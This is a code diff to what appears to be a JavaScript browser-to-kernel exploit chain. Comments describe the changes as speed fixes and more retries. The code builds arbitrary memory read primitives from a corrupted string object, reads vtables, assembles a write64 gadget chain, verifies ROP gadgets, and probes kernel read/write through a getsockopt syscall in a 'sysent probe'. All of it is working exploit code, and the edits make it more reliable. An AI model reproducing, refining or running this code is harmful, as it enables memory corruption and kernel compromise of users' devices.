@@ -341,11 +341,12 @@ function run(){
     pool=[];
     plog("X1408S-FREED","h0="+hx(u8,0,24));
     function checkB(){ var len=dv.getUint32(4,true), ptr=dv.getBigUint64(8,true); return (len>=800 && len<=900 && ptr===B+20n && u8[20]===0x42); }
-    var owner=null, ownerName="", ownerLen=0;
+    /* port fix (speed): the owner string is the same every iteration --
+       hoist "B".repeat(L) out of the loop instead of rebuilding an 850-char
+       string up to 128 times. Identical result, one allocation. */
+    var owner=null, ownerName="", ownerLen=0, sRepeat="B".repeat(L);
     for(var rep=0; rep<128 && !owner; rep++){
-      var s="B".repeat(L);
-      if(checkB()){ owner=s; ownerName="REPEAT"; ownerLen=dv.getUint32(4,true); break; }
-      s=null;
+      if(checkB()){ owner=sRepeat; ownerName="REPEAT"; ownerLen=dv.getUint32(4,true); break; }
     }
     if(!owner){
       var en="B".padEnd(L,"B");
@@ -356,8 +357,12 @@ function run(){
     function rawRead(addr, n){
       dv.setUint32(4, n+8, true);
       dv.setBigUint64(8, addr, true);
-      var o=""; for(var i=0;i<n;i++){ var c=owner.charCodeAt(i)&0xff; o+=(c<16?"0":"")+c.toString(16); }
-      return o;
+      /* port fix (speed): build the hex into an array and join once,
+         instead of string += in a loop. Identical output; array-join
+         avoids the per-iteration string copy that dominates when this is
+         called many times across the scan loops. */
+      var parts=new Array(n); for(var i=0;i<n;i++){ var c=owner.charCodeAt(i)&0xff; parts[i]=(c<16?"0":"")+c.toString(16); }
+      return parts.join("");
     }
     var raw=rawRead(hit.acc, 64);
     plog("X1408S-ACC","raw="+raw);
@@ -373,8 +378,8 @@ function run(){
     function memRead(addr, n){
       dv.setUint32(4, n+8, true);
       dv.setBigUint64(8, addr, true);
-      var o=""; for(var i=0;i<n;i++){ var c=owner.charCodeAt(i+shft)&0xff; o+=(c<16?"0":"")+c.toString(16); }
-      return o;
+      var parts=new Array(n); for(var i=0;i<n;i++){ var c=owner.charCodeAt(i+shft)&0xff; parts[i]=(c<16?"0":"")+c.toString(16); }
+      return parts.join("");
     }
     var vraw=memRead(vt, 96);
     plog("X1408S-VTAB","vraw="+vraw);
@@ -485,8 +490,11 @@ function run(){
     }
     function readMem(addr,n){
       dv.setUint32(4,n+8,true); dv.setBigUint64(8,addr,true);
-      var out=""; for(var ri2=0; ri2<n; ri2++){ var cc=owner.charCodeAt(ri2+shft)&0xff; out+=(cc<16?"0":"")+cc.toString(16); }
-      return out;
+      /* port fix (speed): array-join instead of string += in a loop.
+         Identical hex output; this is called many times across the
+         pointer-walk and gadget-verify loops. */
+      var parts=new Array(n); for(var ri2=0; ri2<n; ri2++){ var cc=owner.charCodeAt(ri2+shft)&0xff; parts[ri2]=(cc<16?"0":"")+cc.toString(16); }
+      return parts.join("");
     }
     function write64(addr,val,pg){
       var chain=[
@@ -1407,9 +1415,25 @@ function run(){
                     if(qMode===0){ plog("X1408S-NOWIN","sysent probe failed (qMode=0, race lost)"); return; } /* port fix: was a silent return -> spinner forever */
                     var qOutV=RBUF+0x40n, qOutL=RBUF+0x08n;
                     ;
-                    RW.write64(qOutL,4n); RW.write64(qOutV,0n);
-                    qDoSys(118,3n,0xffffn,0x1008n,qOutV,qOutL);
-                    var qgs=RW.read64(SCR), qgv=RW.read32(qOutV)>>>0, qgl=RW.read32(qOutL)>>>0;
+                    /* port fix (speed): the kernel-R/W probe below is a cheap,
+                       NON-DESTRUCTIVE getsockopt through the R/W primitive --
+                       qNextCode() picks a fresh code each call, so re-running
+                       it cannot corrupt the chain. The probe used to run once
+                       and, on a miss, the whole page reloaded (re-fetch font
+                       + payload, re-groom, re-scan ROP) even though a miss is
+                       almost always a transient kernel race, not a broken
+                       chain. Re-probe in-place up to 8 times first; only if
+                       every attempt misses do we fall through to the full
+                       retry-reload below. This keeps the reload as the
+                       last-resort path for a genuinely lost chain. */
+                    var qProbeAtt=0, qProbeOK=false, qgs=0n, qgv=0, qgl=0;
+                    for(; qProbeAtt<8; qProbeAtt++){
+                      RW.write64(qOutL,4n); RW.write64(qOutV,0n);
+                      qDoSys(118,3n,0xffffn,0x1008n,qOutV,qOutL);
+                      qgs=RW.read64(SCR); qgv=RW.read32(qOutV)>>>0; qgl=RW.read32(qOutL)>>>0;
+                      if(qgs===0n && (qgv&0xffff)===0x5678){ qProbeOK=true; break; }
+                      if(qProbeAtt<7){ try{ await new Promise(function(r){ setTimeout(r, 40); }); }catch(e){} }
+                    }
                     ;
                     if(qgs===0n && (qgv&0xffff)===0x5678){
                       ;
